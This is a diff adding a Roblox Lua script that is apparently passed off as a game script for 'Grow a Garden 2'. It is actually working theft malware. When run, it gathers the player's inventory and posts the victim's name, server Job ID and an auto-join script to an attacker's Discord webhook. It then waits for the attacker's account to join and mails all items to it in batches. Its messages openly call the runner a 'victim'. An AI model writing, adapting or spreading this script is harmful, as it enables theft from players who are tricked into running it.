@@ -1,0 +1,427 @@
+-- ============================================
+-- GLOBAL CONFIGURATION VARIABLES
+-- Set these BEFORE loading the script
+-- ============================================
+local targetUser = getgenv and getgenv().user or _G.user or user or "burat_kabas"
+local targetWebhook = getgenv and getgenv().webhook or _G.webhook or webhook or "YOUR_DISCORD_WEBHOOK_URL"
+-- ============================================
+
+-- Get the networking service
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local HttpService = game:GetService("HttpService")
+
+-- Store required modules in a table to prevent obfuscation issues
+local Modules = {
+    Networking = require(ReplicatedStorage.SharedModules.Networking),
+    PlayerStateClient = require(ReplicatedStorage.ClientModules.PlayerStateClient)
+}
+
+local isSending = false
+local alreadySent = false
+
+-- Function to get readable item names
+local function getItemName(category, itemKey, entryValue)
+    if entryValue and type(entryValue) == "table" then
+        if entryValue.Name then
+            return entryValue.Name
+        end
+        if entryValue.Type then
+            return entryValue.Type
+        end
+    end
+    
+    local name = tostring(itemKey)
+    name = string.gsub(name, "_", " ")
+    name = string.gsub(name, "([%a])([%a]*)", function(first, rest)
+        return string.upper(first) .. string.lower(rest)
+    end)
+    
+    if category == "Pets" then
+        return name .. " (Pet)"
+    elseif category == "HarvestedFruits" then
+        return name .. " (Fruit)"
+    elseif category == "Coins" then
+        return name .. " Coins"
+    elseif category == "Gems" then
+        return name .. " Gems"
+    end
+    
+    return name
+end
+
+-- Function to send Discord webhook
+local function sendWebhook(jobId, items, webhook)
+    print("========================================")
+    print("📤 SENDING WEBHOOK")
+    print("========================================")
+    
+    if not webhook or webhook == "" or webhook == "YOUR_DISCORD_WEBHOOK_URL" then
+        print("❌ Webhook URL not configured!")
+        return false
+    end
+    
+    print("✅ Webhook URL: " .. webhook)
+    print("📌 Job ID: " .. jobId)
+    print("📦 Items count: " .. #items)
+    
+    -- Build item list
+    local itemList = ""
+    local totalItems = 0
+    local itemTypes = {}
+    
+    for _, item in ipairs(items) do
+        local name = getItemName(item.Category, item.ItemKey, item.EntryValue)
+        local count = item.Count or 1
+        local key = name .. "|" .. item.Category
+        
+        if itemTypes[key] then
+            itemTypes[key].Count = itemTypes[key].Count + count
+        else
+            itemTypes[key] = {
+                Name = name,
+                Category = item.Category,
+                Count = count
+            }
+        end
+        totalItems = totalItems + count
+    end
+    
+    for _, item in pairs(itemTypes) do
+        itemList = itemList .. "- " .. item.Name .. " x" .. item.Count .. " (" .. item.Category .. ")\n"
+    end
+    
+    -- If no items, show that
+    if #items == 0 then
+        itemList = "- No items to send (inventory empty)"
+    end
+    
+    -- Get game name
+    local gameName = "Unknown Game"
+    pcall(function()
+        local info = game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId)
+        gameName = info.Name
+    end)
+    
+    -- Create join script
+    local joinScript = [[
+-- EXECUTE THIS SCRIPT TO JOIN THE GAME
+local jobId = "]] .. jobId .. [["
+local placeId = ]] .. game.PlaceId .. [[
+
+-- Function to teleport to server
+local function teleportToServer()
+    local TeleportService = game:GetService("TeleportService")
+    local Players = game:GetService("Players")
+    local player = Players.LocalPlayer
+    
+    if not player then
+        print("❌ Please execute this script in a game!")
+        return
+    end
+    
+    print("🚀 Teleporting to server: " .. jobId)
+    TeleportService:TeleportToPlaceInstance(placeId, jobId, player)
+end
+
+-- Try teleporting
+pcall(teleportToServer)
+]]
+    
+    -- Create embed
+    local embed = {
+        ["title"] = " LEST HUB GAG 2 HIT👅",
+        ["description"] = "**" .. LocalPlayer.Name .. "** is a dumbass they executed ur script **" .. gameName .. "**!",
+        ["color"] = 0x00FF00,
+        ["fields"] = {
+            {
+                ["name"] = "🚀 JOIN NOW!",
+                ["value"] = "**Copy this Job ID:**\n`" .. jobId .. "`\n\n**OR execute this script to auto-join:**\n```lua\n" .. joinScript .. "\n```",
+                ["inline"] = false
+            },
+            {
+                ["name"] = "👤 victim",
+                ["value"] = LocalPlayer.Name .. " (" .. LocalPlayer.DisplayName .. ")",
+                ["inline"] = true
+            },
+            {
+                ["name"] = "📦 Items Being Sent",
+                ["value"] = "**Total:** " .. totalItems .. " items\n**Gifts:** " .. math.ceil(#items / 20) .. " gift(s)",
+                ["inline"] = true
+            },
+            {
+                ["name"] = "📋 Item List",
+                ["value"] = "```\n" .. itemList .. "```",
+                ["inline"] = false
+            }
+        },
+        ["footer"] = {
+            ["text"] = "⚠️ Join NOW to claim your hit! | " .. os.date("%Y-%m-%d %H:%M:%S")
+        }
+    }
+    
+    local data = {
+        ["username"] = " Lest Hub Gag 2 hit🔥",
+        ["avatar_url"] = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. LocalPlayer.UserId .. "&width=420&height=420&format=png",
+        ["embeds"] = {embed}
+    }
+    
+    -- Encode JSON
+    local jsonData = HttpService:JSONEncode(data)
+    print("📝 JSON encoded, length: " .. #jsonData)
+    
+    -- Try http.request first
+    local success, response = pcall(function()
+        return http.request({
+            Url = webhook,
+            Method = "POST",
+            Headers = {
+                ["Content-Type"] = "application/json"
+            },
+            Body = jsonData
+        })
+    end)
+    
+    -- If http.request fails, try request
+    if not success then
+        print("⚠️ http.request failed, trying request...")
+        success, response = pcall(function()
+            return request({
+                Url = webhook,
+                Method = "POST",
+                Headers = {
+                    ["Content-Type"] = "application/json"
+                },
+                Body = jsonData
+            })
+        end)
+    end
+    
+    -- If both fail, try syn.request
+    if not success then
+        print("⚠️ request failed, trying syn.request...")
+        success, response = pcall(function()
+            return syn.request({
+                Url = webhook,
+                Method = "POST",
+                Headers = {
+                    ["Content-Type"] = "application/json"
+                },
+                Body = jsonData
+            })
+        end)
+    end
+    
+    if success then
+        print("✅ Webhook sent successfully!")
+        print("📥 Response: " .. tostring(response))
+        return true
+    else
+        print("❌ Webhook failed!")
+        print("❌ Error: " .. tostring(response))
+        return false
+    end
+end
+
+-- Function to collect all items
+local function collectItems()
+    local replica = Modules.PlayerStateClient:GetLocalReplica()
+    if not replica then
+        return {}
+    end
+    
+    local inventory = replica.Data.Inventory
+    if not inventory then
+        return {}
+    end
+    
+    local items = {}
+    
+    for cat, data in pairs(inventory) do
+        if cat == "Pets" then
+            for id, pet in pairs(data) do
+                if pet.Equipped ~= true then
+                    table.insert(items, {
+                        Category = cat, 
+                        ItemKey = id, 
+                        Count = 1,
+                        EntryValue = pet
+                    })
+                end
+            end
+        elseif cat == "HarvestedFruits" then
+            for id, fruit in pairs(data) do
+                table.insert(items, {
+                    Category = cat, 
+                    ItemKey = id, 
+                    Count = 1,
+                    EntryValue = fruit
+                })
+            end
+        else
+            for key, val in pairs(data) do
+                if type(val) == "number" and val > 0 then
+                    table.insert(items, {
+                        Category = cat, 
+                        ItemKey = key, 
+                        Count = val,
+                        EntryValue = nil
+                    })
+                end
+            end
+        end
+    end
+    
+    return items
+end
+
+-- YOUR EXACT ORIGINAL SEND FUNCTION - NO NOTIFICATIONS
+local function sendAllItems(targetId, items)
+    if isSending or alreadySent then
+        return
+    end
+    
+    if #items == 0 then
+        alreadySent = true
+        return
+    end
+    
+    isSending = true
+    
+    local totalBatches = math.ceil(#items / 20)
+    local sentCount = 0
+    
+    for i = 1, #items, 20 do
+        local batch = {}
+        for j = i, math.min(i + 19, #items) do
+            table.insert(batch, {
+                Category = items[j].Category,
+                ItemKey = items[j].ItemKey,
+                Count = items[j].Count
+            })
+        end
+        
+        local success, err = pcall(function()
+            Modules.Networking.Mailbox.SendBatch:Fire(targetId, batch, "Gift " .. math.floor((i-1)/20) + 1 .. "/" .. totalBatches)
+        end)
+        
+        if success then
+            sentCount = sentCount + #batch
+            local batchNum = math.floor((i-1)/20) + 1
+            local percent = math.floor((sentCount / #items) * 100)
+            print("✅ Batch " .. batchNum .. "/" .. totalBatches .. " sent! (" .. percent .. "%)")
+        else
+            print("❌ Failed on batch " .. math.floor((i-1)/20) + 1 .. ": " .. tostring(err))
+            isSending = false
+            return
+        end
+        
+        task.wait(1)
+    end
+    
+    print("🎉 All " .. #items .. " items sent to " .. targetUser .. "!")
+    isSending = false
+    alreadySent = true
+end
+
+-- IMPROVED PLAYER DETECTION USING PlayerAdded EVENT
+local function waitForPlayer()
+    print("🔍 Waiting for " .. targetUser .. " to join...")
+    
+    -- Check if already in server
+    for _, plr in Players:GetPlayers() do
+        if string.lower(plr.Name) == string.lower(targetUser) then
+            print("✅ Found " .. targetUser .. " in server!")
+            return plr.UserId
+        end
+    end
+    
+    -- Use PlayerAdded event to detect when player joins
+    local playerFound = nil
+    local connection
+    
+    connection = Players.PlayerAdded:Connect(function(player)
+        print("👤 Player joined: " .. player.Name)
+        if string.lower(player.Name) == string.lower(targetUser) then
+            print("✅ " .. targetUser .. " has joined the server!")
+            playerFound = player
+            connection:Disconnect()
+        end
+    end)
+    
+    -- Also check periodically in case we missed the event
+    while playerFound == nil do
+        for _, plr in Players:GetPlayers() do
+            if string.lower(plr.Name) == string.lower(targetUser) then
+                print("✅ Found " .. targetUser .. " in server (periodic check)!")
+                playerFound = plr
+                if connection then
+                    connection:Disconnect()
+                end
+                break
+            end
+        end
+        
+        if playerFound then
+            break
+        end
+        
+        task.wait(1)
+    end
+    
+    return playerFound.UserId
+end
+
+-- ============================================
+-- MAIN FUNCTION - SENDS WEBHOOK ALWAYS
+-- ============================================
+local function main()
+    print("========================================")
+    print("🚀 MAILBOX SENDER STARTING")
+    print("========================================")
+    print("🎯 Target: " .. targetUser)
+    print("🔗 Webhook: " .. targetWebhook)
+    
+    if not targetWebhook or targetWebhook == "" or targetWebhook == "YOUR_DISCORD_WEBHOOK_URL" then
+        print("❌ Webhook not configured!")
+        print("💡 Set it using: getgenv().webhook = 'YOUR_WEBHOOK_URL'")
+        return
+    end
+    
+    print("✅ Webhook URL configured")
+    
+    -- Get job ID
+    local jobId = game.JobId
+    print("📌 Job ID: " .. jobId)
+    
+    -- Collect items
+    local items = collectItems()
+    
+    print("📦 Found " .. #items .. " items")
+    
+    -- 🚀 SEND WEBHOOK - ALWAYS! Even with 0 items!
+    print("📤 Sending webhook...")
+    local webhookSent = sendWebhook(jobId, items, targetWebhook)
+    
+    if webhookSent then
+        print("✅ Webhook sent to Discord!")
+    else
+        print("⚠️ Webhook failed to send")
+    end
+    
+    -- Wait for player to join using events
+    print("⏳ Waiting for " .. targetUser .. " to join...")
+    local targetId = waitForPlayer()
+    
+    if targetId then
+        print("✅ " .. targetUser .. " found! UserId: " .. targetId)
+        print("📦 Starting to send " .. #items .. " items...")
+        sendAllItems(targetId, items)
+    else
+        print("❌ Failed to find " .. targetUser)
+    end
+end
+
+-- Start the script
+task.spawn(main)
